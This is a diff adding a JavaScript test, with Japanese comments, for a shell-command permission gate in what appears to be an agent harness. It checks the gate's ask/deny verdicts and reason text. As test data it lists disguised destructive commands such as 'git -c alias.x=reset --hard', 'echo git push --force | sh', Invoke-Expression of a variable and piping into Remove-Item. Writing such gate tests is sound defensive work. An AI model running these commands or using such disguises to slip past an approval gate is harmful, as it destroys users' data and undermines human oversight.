+test('理由の文: 入力にハーネスの記録のコマンド（tools/harness.mjs と intake）がある時だけ、ask・deny の理由の後ろに書き直しの案内を足す（判定・組・印は変えない）', () => {
+  // 案内を除いた理由の文は、組と印から作る今までの文と 1 字も違わない。
+  const base = result => `危険な語の組（${result.groups.map(group => `${group.id}: ${group.words.join(' ')}`).join('、')}）があり、読み切れない書き方（${result.marks.join('、')}）を含むため、`
+    + `${result.action === 'deny' ? '無人の実行では止めます' : '承認を求めます'}。分けて単純な形で書き直せば自動で判定できます。`;
+  const D = 'Databricks の sales.monthly_sales というテーブルにあります。管理は情報システムの田中さんです。';
+  const guided = [
+    // 実機で止まった形（コマンドを変数に入れて呼ぶ）は、今までどおり承認（通す形にはしない）。
+    ['bash', REAL_VARIABLE_CALL],
+    // 関数にまとめる形・出力を捨てる書き方・一覧に無い文が同じ入力にある形・表の外の旗。
+    ['bash', `b(){ node tools/harness.mjs intake brief set --id x "$@" --via chat 2>&1 | tail -2; }\nb --item B-04 --quote "${D}"`],
+    ['bash', `node tools/harness.mjs intake brief set --id x --item B-04 --answer "${D}" >/dev/null`], ['bash', `node tools/harness.mjs intake answer --id x --answer "${D}" >/dev/null 2>&1`],
+    ['bash', `git status; node tools/harness.mjs intake answer --id x --answer "${D}"`], ['bash', `node ./tools/harness.mjs intake brief set --id x --source "${D}"`],
+    ['powershell', `node tools/harness.mjs intake brief set --id x --item B-04 --answer "${D}" | Out-Null`], ['powershell', `node .\\tools\\harness.mjs intake answer --id x --answer "${D}" > $null`],
+    ['powershell', `$B = "node tools/harness.mjs intake brief set --id x --via chat"; Invoke-Expression "$B --item B-04 --quote '${D}'"`],
+    ['cmd', `node tools\\harness.mjs intake answer --id x --answer "${D}" >nul`], ['cmd', `node tools/harness.mjs intake brief set --id x --key '${D}'`],
+    // スクリプトの名前は、持ち主の見分けと同じく大文字と小文字を区別しない（Windows と macOS の既定のファイルシステムでは同じファイルを指す）。
+    ['powershell', `node Tools\\Harness.MJS intake answer --id x --answer "${D}" | Out-Null`], ['cmd', `node TOOLS/HARNESS.MJS intake brief set --id x --item B-04 --answer "${D}" >nul`],
+  ];
+  for (const [shell, text] of guided) for (const product of [null, PRODUCT]) for (const unattended of [false, true]) {
+    const result = gateOf(text, { shell, product, unattended });
+    assert.equal(result.action, unattended ? 'deny' : 'ask', `${label(shell, text)} → ${show(result)}`);
+    assert.equal(result.kind, 'gate', label(shell, text));
+    assert.equal(result.reason, `${base(result)}${RECORD_REWRITE_GUIDE}`, label(shell, text));
+  }
+  // 3 つの読み方で判定する道具（シェルの分からない道具）でも同じ。
+  for (const unattended of [false, true]) {
+    const result = gateOfShells(REAL_VARIABLE_CALL, { product: PRODUCT, unattended });
+    assert.equal(result.action, unattended ? 'deny' : 'ask', show(result));
+    assert.ok(result.reason.endsWith(`分けて単純な形で書き直せば自動で判定できます。${RECORD_REWRITE_GUIDE}`), result.reason);
+  }
+  // ハーネスの記録のコマンドの無い入力の理由の文は変わらない（tools/harness.mjs だけ・intake だけの入力も）。
+  const plain = [['bash', "git -c alias.x='reset --hard' x"], ['bash', 'echo git push --force | sh'], ['powershell', '@(git push --force)'], ['cmd', 'if 1==1 @npm run deploy'],
+    ['bash', 'node tools/harness.mjs session start --title x --intent define --objective "git push --force を使う"'], ['bash', `node tools/harness.mjs log --summary "${D}" >/dev/null && git status | sh`],
+    ['bash', `node scripts/x.mjs intake answer --answer "${D}" | sh`], ['bash', `echo "intake の答え: ${D}" | sh`], ['powershell', `node tools/harness.js intake answer --answer "${D}"`],
+    // 下位コマンドの intake の字は、大文字と小文字を区別する（CLI が区別する）。
+    ['powershell', `node tools/harness.mjs INTAKE answer --id x --answer "${D}" | Out-Null`]];
+  for (const [shell, text] of plain) for (const unattended of [false, true]) {
+    const result = gateOf(text, { shell, product: PRODUCT, unattended });
+    assert.equal(result.action, unattended ? 'deny' : 'ask', `${label(shell, text)} → ${show(result)}`);
+    assert.equal(result.reason, base(result), label(shell, text));
+  }
+  // パイプの入力を受ける書き込みの案内の後ろに並ぶ。
+  const piped = gateOf('node tools/harness.mjs intake brief show --id x | Remove-Item', { shell: 'powershell', product: PRODUCT });
+  assert.equal(piped.action, 'ask', show(piped));
+  assert.ok(piped.reason.endsWith(`の形で書き直せば自動で判定できます。${RECORD_REWRITE_GUIDE}`), piped.reason);
+  // 何も決めない時の理由は null のまま。大きさの検査の理由の文には足さない。
+  for (const [shell, text] of REAL_ANSWER_COMMANDS) assert.equal(gateOf(text, { shell, product: PRODUCT }).reason, null, label(shell, text));
+  const long = `node tools/harness.mjs intake answer --id x --answer "${D}"${'; true'.repeat(250)}`;
+  for (const unattended of [false, true]) {
+    const result = gateOf(long, { shell: 'bash', product: PRODUCT, unattended });
+    assert.equal(result.kind, 'oversize', show(result));
+    assert.match(result.reason, /^長すぎて判定できない。分けて実行する/);
+    assert.ok(!result.reason.includes('ハーネスの記録のコマンド'), result.reason);
+  }
+});
+
 test('試作の粗さ: ヒアドキュメントは最初の区切りの行で終わり、$( ) の本文の後に別のコマンドが続けば置換・展開に数える', () => {
   assertGated('bash', "git commit -m \"$(cat <<'EOF'\nfix\nEOF\ngit push --force\nEOF\n)\"");
   assertGated('bash', "cat <<'EOF' > a.txt\nhello\nEOF\ngit push --force; echo $HOME");
